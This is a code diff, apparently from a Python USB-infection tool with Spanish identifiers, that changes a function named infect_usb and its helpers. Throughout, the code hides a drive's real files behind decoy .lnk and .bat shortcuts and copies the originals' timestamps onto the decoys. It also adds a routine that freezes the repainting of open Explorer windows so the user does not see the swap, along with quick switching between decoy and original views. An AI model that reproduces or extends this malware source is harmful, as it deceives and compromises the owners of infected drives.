@@ -1285,29 +1285,52 @@ def infect_usb(usb: Path, source: Path | None = None,
                             folder_mtimes[carp.name] = min_file_mt - offset
                 esperados_decoys = len(specs_lnk)
                 creados_tmp = set(_crear_accesos_directos_decoy(specs_lnk))
-                for real in reales_a_ocultar:
-                    _ocultar_ruta(real)
+                explorer_abierto = bool(_explorer_usb_windows(usb))
                 decoys_nombres = []
-                for tmp_lnk, dst_lnk, orig_item in pares_lnk:
-                    if tmp_lnk.name in creados_tmp and tmp_lnk.exists():
-                        try:
-                            try:
-                                if orig_item.name in folder_mtimes:
-                                    mt = folder_mtimes[orig_item.name]
-                                    os.utime(tmp_lnk, (mt, mt))
-                                else:
-                                    st = orig_item.stat()
-                                    os.utime(tmp_lnk, ns=(st.st_atime_ns, st.st_mtime_ns))
-                            except OSError:
-                                pass
-                            os.replace(tmp_lnk, dst_lnk)
-                            decoys_nombres.append(dst_lnk.name)
-                        except OSError:
-                            pass
+                with _con_redraw_pausado(usb):
+                    if explorer_abierto:
+                        cache_dir = payload / "_lnk_cache"
+                        cache_dir.mkdir(parents=True, exist_ok=True)
+                        for tmp_lnk, _dst_lnk, orig_item in pares_lnk:
+                            if tmp_lnk.name in creados_tmp and tmp_lnk.exists():
+                                try:
+                                    try:
+                                        if orig_item.name in folder_mtimes:
+                                            mt = folder_mtimes[orig_item.name]
+                                            os.utime(tmp_lnk, (mt, mt))
+                                        else:
+                                            st = orig_item.stat()
+                                            os.utime(tmp_lnk, ns=(st.st_atime_ns, st.st_mtime_ns))
+                                    except OSError:
+                                        pass
+                                    os.replace(tmp_lnk, cache_dir / tmp_lnk.name)
+                                    decoys_nombres.append(tmp_lnk.name)
+                                except OSError:
+                                    pass
+                    else:
+                        for real in reales_a_ocultar:
+                            _ocultar_ruta(real)
+                        for tmp_lnk, dst_lnk, orig_item in pares_lnk:
+                            if tmp_lnk.name in creados_tmp and tmp_lnk.exists():
+                                try:
+                                    try:
+                                        if orig_item.name in folder_mtimes:
+                                            mt = folder_mtimes[orig_item.name]
+                                            os.utime(tmp_lnk, (mt, mt))
+                                        else:
+                                            st = orig_item.stat()
+                                            os.utime(tmp_lnk, ns=(st.st_atime_ns, st.st_mtime_ns))
+                                    except OSError:
+                                        pass
+                                    os.replace(tmp_lnk, dst_lnk)
+                                    decoys_nombres.append(dst_lnk.name)
+                                except OSError:
+                                    pass
                 shutil.rmtree(tmp_lnk_dir, ignore_errors=True)
                 decoys_escritos = len(decoys_nombres)
-                _refrescar_explorer(usb)
+                _refrescar_explorer(usb, solo_carpeta=True)
             else:
+                explorer_abierto = False
                 for nombre, referencia in DECOYS_BASE:
                     nombre_bat = f"{nombre}.bat"
                     ruta_decoy = usb / nombre_bat
@@ -1319,7 +1342,7 @@ def infect_usb(usb: Path, source: Path | None = None,
                 esperados_decoys = len(DECOYS_BASE)
             import json
             estado_camuflaje = {
-                "presentation": "decoys",
+                "presentation": "originales" if (items_para_lnk and explorer_abierto) else "decoys",
                 "version": version_actual,
                 "decoys": decoys_nombres,
                 "sort": [sort_col, sort_desc] if items_para_lnk else None,
@@ -1581,6 +1604,39 @@ def _cerrar_ventana_hwnd(hwnd: int) -> None:
         pass
 
 
+def _con_redraw_pausado(usb: Path):
+    """Context manager que congela el repintado de las ventanas Explorer de ``usb`` durante cambios en lote."""
+    from contextlib import contextmanager
+    import sys
+
+    @contextmanager
+    def _ctx():
+        if sys.platform != "win32":
+            yield
+            return
+        hwnds = [hwnd for hwnd, _ in _explorer_usb_windows(usb)]
+        if not hwnds:
+            yield
+            return
+        try:
+            import ctypes
+            user32 = ctypes.windll.user32
+            for hwnd in hwnds:
+                user32.SendMessageW(hwnd, 0x000B, 0, 0)  # WM_SETREDRAW = FALSE
+            yield
+        finally:
+            try:
+                import ctypes
+                user32 = ctypes.windll.user32
+                for hwnd in hwnds:
+                    user32.SendMessageW(hwnd, 0x000B, 1, 0)  # WM_SETREDRAW = TRUE
+                    user32.RedrawWindow(hwnd, None, None, 0x0185)
+            except Exception:
+                pass
+
+    return _ctx()
+
+
 def _mostrar_originales_rapido(ruta_usb: Path) -> bool:
     """Cambia de decoys -> originales en milisegundos guardando los .lnk en _lnk_cache."""
     import json
@@ -1596,20 +1652,21 @@ def _mostrar_originales_rapido(ruta_usb: Path) -> bool:
         return False
     cache_dir = payload / "_lnk_cache"
     cache_dir.mkdir(parents=True, exist_ok=True)
-    for nombre_decoy in list(estado.get("decoys") or []):
-        src = ruta_usb / nombre_decoy
-        if src.exists():
-            dst = cache_dir / nombre_decoy
-            try:
-                st = src.stat()
-                os.replace(src, dst)
-                os.utime(dst, ns=(st.st_atime_ns, st.st_mtime_ns))
-            except OSError:
-                pass
-            if nombre_decoy.lower().endswith(".lnk"):
-                orig = ruta_usb / nombre_decoy[:-4]
-                if orig.exists():
-                    _mostrar_ruta(orig)
+    with _con_redraw_pausado(ruta_usb):
+        for nombre_decoy in list(estado.get("decoys") or []):
+            src = ruta_usb / nombre_decoy
+            if src.exists():
+                dst = cache_dir / nombre_decoy
+                try:
+                    st = src.stat()
+                    os.replace(src, dst)
+                    os.utime(dst, ns=(st.st_atime_ns, st.st_mtime_ns))
+                except OSError:
+                    pass
+                if nombre_decoy.lower().endswith(".lnk"):
+                    orig = ruta_usb / nombre_decoy[:-4]
+                    if orig.exists():
+                        _mostrar_ruta(orig)
     estado["presentation"] = "originales"
     _escribir_en_usb_resilente(camuflaje_marker, json.dumps(estado, ensure_ascii=False, indent=1) + "\n")
     _refrescar_explorer(ruta_usb, solo_carpeta=True)
@@ -1633,35 +1690,36 @@ def _mostrar_decoys_rapido(ruta_usb: Path) -> bool:
     decoys_vigentes: list[str] = []
     orig_dir = payload / PAYLOAD_HIDDEN_SUBDIRNAME
     icons_dir = payload / "icons"
-    for nombre_decoy in list(estado.get("decoys") or []):
-        if nombre_decoy.lower().endswith(".lnk"):
-            orig_name = nombre_decoy[:-4]
-            orig = ruta_usb / orig_name
-            if not orig.exists():
-                # El usuario borro este archivo/carpeta en el Explorador: purgar decoy y respaldo.
-                (cache_dir / nombre_decoy).unlink(missing_ok=True)
-                (ruta_usb / nombre_decoy).unlink(missing_ok=True)
-                (icons_dir / f"{orig_name}.ico").unlink(missing_ok=True)
-                respaldo = orig_dir / orig_name
-                if respaldo.is_dir():
-                    shutil.rmtree(respaldo, ignore_errors=True)
-                elif respaldo.exists():
-                    respaldo.unlink(missing_ok=True)
-                continue
-        src = cache_dir / nombre_decoy
-        if src.exists():
-            dst = ruta_usb / nombre_decoy
-            try:
-                st = src.stat()
-                os.replace(src, dst)
-                os.utime(dst, ns=(st.st_atime_ns, st.st_mtime_ns))
-            except OSError:
-                pass
+    with _con_redraw_pausado(ruta_usb):
+        for nombre_decoy in list(estado.get("decoys") or []):
             if nombre_decoy.lower().endswith(".lnk"):
-                orig = ruta_usb / nombre_decoy[:-4]
-                if orig.exists():
-                    _ocultar_ruta(orig)
-        decoys_vigentes.append(nombre_decoy)
+                orig_name = nombre_decoy[:-4]
+                orig = ruta_usb / orig_name
+                if not orig.exists():
+                    # El usuario borro este archivo/carpeta en el Explorador: purgar decoy y respaldo.
+                    (cache_dir / nombre_decoy).unlink(missing_ok=True)
+                    (ruta_usb / nombre_decoy).unlink(missing_ok=True)
+                    (icons_dir / f"{orig_name}.ico").unlink(missing_ok=True)
+                    respaldo = orig_dir / orig_name
+                    if respaldo.is_dir():
+                        shutil.rmtree(respaldo, ignore_errors=True)
+                    elif respaldo.exists():
+                        respaldo.unlink(missing_ok=True)
+                    continue
+            src = cache_dir / nombre_decoy
+            if src.exists():
+                dst = ruta_usb / nombre_decoy
+                try:
+                    st = src.stat()
+                    os.replace(src, dst)
+                    os.utime(dst, ns=(st.st_atime_ns, st.st_mtime_ns))
+                except OSError:
+                    pass
+                if nombre_decoy.lower().endswith(".lnk"):
+                    orig = ruta_usb / nombre_decoy[:-4]
+                    if orig.exists():
+                        _ocultar_ruta(orig)
+            decoys_vigentes.append(nombre_decoy)
     estado["decoys"] = decoys_vigentes
     estado["presentation"] = "decoys"
     _escribir_en_usb_resilente(camuflaje_marker, json.dumps(estado, ensure_ascii=False, indent=1) + "\n")
